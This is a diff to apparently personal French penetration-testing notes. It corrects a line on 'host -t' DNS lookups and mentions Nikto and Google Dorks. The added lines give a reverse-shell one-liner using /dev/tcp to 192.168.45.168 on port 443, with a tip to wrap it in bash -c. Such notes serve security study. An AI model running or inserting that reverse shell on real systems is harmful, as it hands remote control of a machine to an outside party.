@@ -14,7 +14,7 @@ TXT : info pour vérification de service etc…
 **Command host **
 host www.example.com 
 Donne le nom de domaine principal associé à l'IPv4/v6.
-> host -t (-t = option -> NS, MX, TXT etc…)
+host -t (-t = option -> NS, MX, TXT etc…)
 Exemple : host -t TXT example.com
 Exemple : htost -t MX example.com (Affiche les serveur mx + leur priorité). 
 
@@ -88,3 +88,7 @@ Nikto
 nikto -h http://target 
 
 Use > Google Dorks
+
+Payload reverse shell.
+Attention le payload suivant sh -i >& /dev/tcp/192.168.45.168/443 0>&1 peut ne pas s'executer.
+Rajouter devant bash -c "payload"
